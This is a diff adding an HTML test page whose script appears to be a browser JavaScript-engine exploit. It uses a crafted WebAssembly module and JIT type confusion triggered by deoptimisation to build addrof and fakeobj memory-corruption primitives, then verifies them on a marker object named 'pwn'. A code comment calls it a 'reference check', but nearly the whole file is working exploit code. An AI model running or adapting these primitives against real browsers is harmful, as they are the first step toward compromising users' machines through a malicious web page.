@@ -1,0 +1,157 @@
+<!doctype html><meta charset="utf-8" />
+<pre id="ondom" style="white-space:pre-wrap;font:15px monospace;background:#0b0b0b;color:#0f0;padding:10px;margin:0">ONSCREEN_START</pre>
+<script>
+(function(){
+  var el=document.getElementById("ondom");
+  function put(s){el.textContent+="\n"+s;}
+  window.__put=put;
+  var orig=console.log.bind(console);
+  console.log=function(){try{put(Array.prototype.join.call(arguments," "));}catch(e){} return orig.apply(null,arguments);};
+  window.addEventListener("error",function(e){put("PAGE_ERROR: "+e.message);});
+})();
+</script>
+<script>
+window.addEventListener("unhandledrejection",function(e){if(window.__put)window.__put("PAGE_REJECT: "+e.reason);});
+</script>
+
+<script>
+    "use strict";
+    // Reference check: confirm object reference handling without debug intrinsics.
+    // addrof: g_ref=obj, ref-getter confusion returns obj's address as i64.
+    // fakeobj: g_i64=addr, i64-getter confusion returns the ref (object) at addr.  Test: fakeobj(addrof(o))===o.
+    const C = (s) => console.log("DBG:" + s);
+    const KEEP = [];
+    const wb = new Uint8Array([
+        0, 97, 115, 109, 1, 0, 0, 0, 1, 12, 3, 96, 0, 0, 96, 0, 1, 111, 96, 0,
+        1, 126, 2, 16, 1, 3, 101, 110, 118, 8, 99, 97, 108, 108, 98, 97, 99,
+        107, 0, 0, 3, 3, 2, 1, 2, 6, 11, 2, 111, 1, 208, 111, 11, 126, 1, 66, 0,
+        11, 7, 27, 4, 5, 103, 95, 114, 101, 102, 3, 0, 5, 103, 95, 105, 54, 52,
+        3, 1, 2, 114, 114, 0, 1, 2, 114, 108, 0, 2, 10, 15, 2, 6, 0, 16, 0, 35,
+        0, 11, 6, 0, 16, 0, 35, 1, 11,
+    ]);
+    const wm = new WebAssembly.Module(wb);
+    const W = 90000;
+    let salt = 1;
+
+    let a_arm = false,
+        a_ap = null;
+    const ax = new WebAssembly.Instance(wm, {
+        env: {
+            callback: () => {
+                if (a_arm) a_ap.deopt = 1;
+            },
+        },
+    }).exports;
+    KEEP.push(ax);
+    function addrof(t) {
+        for (let a = 0; a < 6; a++) {
+            function A() {}
+            function B() {}
+            Object.defineProperty(A.prototype, "x", {
+                get: ax.rl,
+                configurable: true,
+            }); // i64 getter
+            Object.defineProperty(B.prototype, "x", {
+                get: ax.rr,
+                configurable: true,
+            }); // ref getter
+            const f = eval("(function af_" + salt++ + "(o){return o.x;})");
+            const i = new A(),
+                r = new B();
+            KEEP.push(A, B, f, i, r);
+            ax.g_ref.value = t;
+            ax.g_i64.value = 43n;
+            a_arm = false;
+            a_ap = B.prototype;
+            for (let k = 0; k < W; k++) {
+                f(i);
+                f(i);
+                f(r);
+            }
+            f(i);
+            a_arm = true;
+            const x = f(r);
+            if (typeof x === "bigint" && (x & 1n) === 1n) return x;
+        }
+        return null;
+    }
+
+    // fakeobj: mirror. Train on the ref-getter (returns objects), then confuse the i64-getter so it yields the
+    // ref materialized from g_i64 (= the object whose tagged address is `addr`).
+    let f_arm = false,
+        f_ap = null;
+    const fx = new WebAssembly.Instance(wm, {
+        env: {
+            callback: () => {
+                if (f_arm) f_ap.deopt = 1;
+            },
+        },
+    }).exports;
+    KEEP.push(fx);
+    function fakeobj(addr) {
+        for (let a = 0; a < 6; a++) {
+            function A() {}
+            function B() {}
+            Object.defineProperty(A.prototype, "x", {
+                get: fx.rr,
+                configurable: true,
+            }); // ref getter (train)
+            Object.defineProperty(B.prototype, "x", {
+                get: fx.rl,
+                configurable: true,
+            }); // i64 getter (confuse -> ref)
+            const f = eval("(function ff_" + salt++ + "(o){return o.x;})");
+            const i = new A(),
+                r = new B();
+            KEEP.push(A, B, f, i, r);
+            fx.g_ref.value = {};
+            fx.g_i64.value = addr | 1n;
+            f_arm = false;
+            f_ap = B.prototype;
+            for (let k = 0; k < W; k++) {
+                f(i);
+                f(i);
+                f(r);
+            }
+            f(i);
+            f_arm = true;
+            const x = f(r);
+            if (typeof x === "object" && x !== null) return x;
+        }
+        return null;
+    }
+
+    function Marker() {
+        this.tag = 0x1337;
+        this.name = "pwn";
+    }
+    const obj = new Marker();
+    KEEP.push(obj);
+    const ad = addrof(obj);
+    C("addrof(obj)=" + (ad === null ? "NULL" : "0x" + (ad & ~1n).toString(16)));
+    if (ad !== null) {
+        const fo = fakeobj(ad);
+        if (fo === null) {
+            C("FAKEOBJ_NULL");
+        } else {
+            C("fakeobj typeof=" + typeof fo);
+            try {
+                C(
+                    "fakeobj.tag=0x" +
+                        (fo.tag >>> 0).toString(16) +
+                        " name=" +
+                        fo.name +
+                        "  ROUNDTRIP=" +
+                        (fo === obj ? "*** SAME OBJECT ***" : "different"),
+                );
+            } catch (e) {
+                C("fakeobj read EXC:" + ((e && e.message) || e));
+            }
+        }
+    }
+    if (location.hash.includes("recon")) {
+        C("__SPIN__");
+        while (true) {}
+    }
+    C("done");
+</script>
